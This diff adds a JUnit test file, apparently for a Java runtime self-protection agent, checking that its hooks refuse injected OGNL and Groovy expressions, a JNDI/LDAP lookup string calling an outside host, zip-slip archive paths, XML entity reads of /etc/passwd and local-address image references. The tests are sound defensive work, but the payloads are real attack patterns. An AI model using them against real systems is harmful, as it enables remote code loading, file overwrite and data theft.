@@ -1,0 +1,197 @@
+package io.ohmyrasp.agent.hook;
+
+import static org.junit.jupiter.api.Assertions.assertEquals;
+
+import example.Engine;
+import io.ohmyrasp.agent.core.Content;
+import io.ohmyrasp.agent.fake.FakeRequest;
+import io.ohmyrasp.agent.observe.Checkpoint;
+import java.util.ArrayList;
+import java.util.Arrays;
+import java.util.List;
+import org.junit.jupiter.api.Test;
+import org.junit.jupiter.api.function.Executable;
+
+/** What scripts, expressions and data decide while something of theirs is at work. */
+class ScriptsTest extends ProgramTest {
+  private static final String SCRIPT = "new ProcessBuilder(\"uptime\").start() // canary";
+
+  /** An engine of the program is given {@code text} and does {@code work} while it is at it. */
+  private static void runs(String engine, String text, Executable work) throws Throwable {
+    var thrown = Engine.evaluate(() -> {
+      OhMyRaspHooks.beforeEvaluate(engine, text);
+      try {
+        work.execute();
+        return null;
+      } catch (Throwable failure) {
+        return failure;
+      }
+    });
+    if (thrown != null) throw thrown;
+  }
+
+  private static void uptime() {
+    start("uptime");
+  }
+
+  @Test
+  void anExpressionThatARequestBroughtMayNotEvenBeEvaluated() {
+    var request = FakeRequest.get("/page?name=%40demo.Tools%40go(1)");
+    serve(request, () -> refused(() -> runs("ognl", "@demo.Tools@go(1)", () -> {})));
+    assertEquals(List.of("write_code block"), events());
+    serve(request, () -> allowed(() -> runs("ognl", "user.name", () -> {})));
+  }
+
+  @Test
+  void anExpressionOfTheProgramStartsNoProgram() {
+    serve(FakeRequest.get("/page"), () -> {
+      refused(() -> runs("ognl", "@demo.Tools@start('uptime')", ScriptsTest::uptime));
+      assertEquals("start_program", last().choice().name().toLowerCase());
+    });
+    assertEquals(List.of("start_program block"), events());
+    // It is over when the engine is done, and then the program works for itself.
+    serve(FakeRequest.get("/page"), () -> {
+      runs("ognl", "user.name", () -> {});
+      allowed(ScriptsTest::uptime);
+    });
+    assertEquals(1, events().size());
+  }
+
+  @Test
+  void whatAnEngineWorkedOnBeforeIsOver() throws Throwable {
+    var askedFor = new ArrayList<Content>();
+    Checkpoint.witness = (seen, verdict) -> askedFor.add(seen.content());
+    // A method that works on one text after the other is on the stack each time.
+    for (String expression : List.of("user.name", "order.price")) runs("ognl", expression, () -> {});
+    assertEquals(Arrays.asList(null, null), askedFor);
+  }
+
+  @Test
+  void theInnermostOneAnswers() {
+    serve(FakeRequest.get("/page"), () -> {
+      // A script of the program may start one. An expression in it may not.
+      allowed(() -> runs("groovy", SCRIPT, ScriptsTest::uptime));
+      refused(() -> runs("groovy", SCRIPT, () -> inner("ognl", "tools.start('uptime')", ScriptsTest::uptime)));
+      allowed(() -> runs("groovy", SCRIPT, () -> {
+        inner("ognl", "user.name", () -> {});
+        uptime();
+      }));
+    });
+  }
+
+  private static void inner(String engine, String text, Executable work) throws Throwable {
+    var thrown = Engine.compile(() -> {
+      OhMyRaspHooks.beforeEvaluate(engine, text);
+      try {
+        work.execute();
+        return null;
+      } catch (Throwable failure) {
+        return failure;
+      }
+    });
+    if (thrown != null) throw thrown;
+  }
+
+  @Test
+  void aScriptOfTheProgramIsWrittenDownAndOneFromOutsideIsRefused() {
+    serve(FakeRequest.get("/jobs"), () -> allowed(() -> runs("groovy", SCRIPT, ScriptsTest::uptime)));
+    assertEquals(List.of("start_program log"), events());
+    // Without a request it is a job, and nobody is there who could have asked for it.
+    allowed(() -> runs("groovy", SCRIPT, ScriptsTest::uptime));
+    assertEquals(1, events().size());
+
+    var sent = FakeRequest.form("/console").with("script", SCRIPT);
+    serve(sent, () -> refused(() -> runs("groovy", sent.getParameter("script"), ScriptsTest::uptime)));
+    assertEquals("start_program block", events().get(events().size() - 1));
+  }
+
+  @Test
+  void anEngineThatSaysNothingIsNotBlamedForWhatAnotherRequestRan() {
+    serve(FakeRequest.get("/page"), () -> runs("ognl", "@demo.Tools@start('uptime')", () -> {}));
+    serve(FakeRequest.get("/page"), () -> allowed(() -> Engine.evaluate(() -> {
+      uptime();
+      return null;
+    })));
+  }
+
+  @Test
+  void whoWasLetInMayUseTheConsole() {
+    var sent = FakeRequest.form("/console").with("script", SCRIPT).user("admin");
+    serve(sent, () -> allowed(() -> runs("groovy", sent.getParameter("script"), ScriptsTest::uptime)));
+    assertEquals(List.of("write_code log", "start_program log"), events());
+  }
+
+  @Test
+  void aNameThatStandsInATextIsLookedUpForWhoeverWroteTheText() {
+    var request = FakeRequest.get("/login").header("X-Name", "${jndi:ldap://192.0.2.9/a}");
+    serve(request, () -> refused(() -> Engine.evaluate(() -> {
+      OhMyRaspHooks.beforeSubstitute("jndi:ldap://192.0.2.9/a");
+      OhMyRaspHooks.beforeLookup("ldap://192.0.2.9/a");
+      return null;
+    })));
+    assertEquals(List.of("load_code block"), events());
+  }
+
+  @Test
+  void anEntryOfAnArchiveStaysInItsDirectory() {
+    var archive = new Object();
+    OhMyRaspHooks.afterZipEntryRead(new java.util.zip.ZipEntry("../../home/shop/notes.txt"), archive);
+    var refusal = refused(() -> OhMyRaspHooks.beforeWrite("/srv/data/../../home/shop/notes.txt"));
+    assertEquals("write_elsewhere", refusal.detection().algorithm());
+    assertEquals("archive", refusal.detection().details().get("decision_basis"));
+    // The next entry is a good one, and after the last the program writes what it likes.
+    OhMyRaspHooks.afterZipEntryRead(new java.util.zip.ZipEntry("notes.txt"), archive);
+    allowed(() -> OhMyRaspHooks.beforeWrite("/srv/data/notes.txt"));
+    OhMyRaspHooks.afterZipLookup(new Object(), "../../home/shop/notes.txt", archive);
+    refused(() -> OhMyRaspHooks.beforeWrite("/srv/data/../../home/shop/notes.txt"));
+    OhMyRaspHooks.closeArchiveReader(archive);
+    allowed(() -> OhMyRaspHooks.beforeWrite("/srv/data/../other/job"));
+  }
+
+  /** A member as a library calls it that reads archives by itself. */
+  public record Member(String getFileName) {}
+
+  @Test
+  void aMemberCountsUntilTheProgramGoesOnInTheArchive() {
+    var archive = new Object();
+    OhMyRaspHooks.beforeMember(new Member("../../home/shop/notes.txt"), archive);
+    // To write the file, the program needs a class for the first time, which comes out of another archive.
+    OhMyRaspHooks.afterZipLookup(new Object(), "shop/Copy.class", new Object());
+    refused(() -> OhMyRaspHooks.beforeWrite("/srv/data/../../home/shop/notes.txt"));
+    // Some libraries have a new reader for each member.
+    OhMyRaspHooks.beforeMember(new Member("notes.txt"), new Object());
+    allowed(() -> OhMyRaspHooks.beforeWrite("/srv/data/../../home/shop/notes.txt"));
+    OhMyRaspHooks.beforeMember(new Member("../../home/shop/notes.txt"), archive);
+    OhMyRaspHooks.beforeMember(null, archive);
+    allowed(() -> OhMyRaspHooks.beforeWrite("/srv/data/../../home/shop/notes.txt"));
+  }
+
+  @Test
+  void aDocumentMayNotBringInAPrivateFile() throws Exception {
+    var file = java.net.URI.create("file:/etc/passwd").toURL();
+    var refusal = refused(() -> OhMyRaspHooks.beforeEntity(file, "a", null));
+    assertEquals("read_private", refusal.detection().algorithm());
+    assertEquals("document", refusal.detection().details().get("decision_basis"));
+    allowed(() -> OhMyRaspHooks.beforeEntity(file, "[xml]", null));
+  }
+
+  @Test
+  void aPageMayShowPicturesFromAnywhereButHere() {
+    var request = FakeRequest.form("/print").with("page",
+        "<img src='https://cdn.example.com/logo.png'><img src='http://localhost:8080/status'><img src='file:/home/shop/orders.png'><img src='img/tea.png'>");
+    serve(request, () -> {
+      request.getParameter("page");
+      allowed(() -> OhMyRaspHooks.beforeReference("https://cdn.example.com/logo.png", null));
+      allowed(() -> OhMyRaspHooks.beforeReference("img/tea.png", "file:///srv/pages/"));
+      allowed(() -> OhMyRaspHooks.beforeReference("data:image/png;base64,AAAA", null));
+      refused(() -> OhMyRaspHooks.beforeReference("http://localhost:8080/status", null));
+      refused(() -> OhMyRaspHooks.beforeReference("file:/home/shop/orders.png", "file:/srv/pages/"));
+    });
+  }
+
+  @Test
+  void aStylesheetOfTheProgramMayBeInPieces() {
+    allowed(() -> OhMyRaspHooks.beforeReference("../common/base.xsl", "file:/srv/app/xsl/sheet.xsl"));
+    refused(() -> OhMyRaspHooks.beforeReference("/etc/passwd", "file:/srv/app/xsl/sheet.xsl"));
+  }
+}
